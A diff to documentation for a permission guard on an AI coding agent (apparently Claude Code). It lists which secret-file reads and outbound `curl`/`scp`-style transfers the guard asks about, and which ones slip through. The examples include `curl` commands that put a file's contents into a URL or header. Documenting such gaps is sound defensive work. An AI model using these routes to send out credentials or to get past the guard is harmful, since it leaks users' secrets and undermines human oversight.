@@ -37,14 +37,14 @@ Model files in pickle-based formats can run code when they are loaded. Prefer sa
 
 ## Credentials
 
-The guard asks before a shell command prints or copies a file that usually holds secrets (`.env`, private SSH keys, `.aws\credentials`, `.npmrc`, `.pypirc`, `.git-credentials`), and before `curl`, `wget`, `Invoke-WebRequest`, `Invoke-RestMethod`, `scp`, `sftp` or `rsync` sends local data to another computer. It does not check the Read, Grep and Glob tools.
+The guard asks before a shell command prints or copies a file that usually holds secrets (`.env`, private SSH keys, `.aws\credentials`, `.npmrc`, `.pypirc`, `.git-credentials`), and before `curl`, `wget`, `Invoke-WebRequest`, `Invoke-RestMethod`, `scp`, `sftp` or `rsync` sends local data to another computer. It does not check the Read, Grep and Glob tools. Nor does it ask when a command reads the login files of Claude Code, Hugging Face or the GitHub CLI.
 
-The optional [secret file rules](install-common.md#secret-file-rules) close the most common of these files to the Read, Edit and Write tools. The installer does not add them. For Grep, Glob, `@` mentions and shell commands such as `cat .env` Claude Code applies them only where it can.
+The optional [secret file rules](install-common.md#secret-file-rules) close the most common secret files, those login files included, to the Read, Edit and Write tools. The installer does not add them. For Grep, Glob, `@` mentions and shell commands such as `cat .env` Claude Code applies them only where it can.
 
 These still pass, with the rules too:
 
 - a secret found by a search through a whole folder (`grep -r KEY .`);
-- a secret file the rules do not name, opened with the Read tool: `.env.development`, `id_ed25519_work`, a project's `.npmrc`;
+- a secret file the rules do not name, opened with the Read tool: `.env.prod`, `id_ed25519_work`, a project's `.npmrc`, a token kept at another path than the rule names;
 - a file opened by a script or an MCP server, or changed with NotebookEdit;
 - a secret that is already in the conversation and is sent as literal text: `curl -d "key=..."`, a URL, a header;
 - a file's content put into a URL or a header: `curl "https://host/?q=$(cat file)"`, `curl -H "X: $(cat file)"` (if the file is one of those above, reading it still asks);
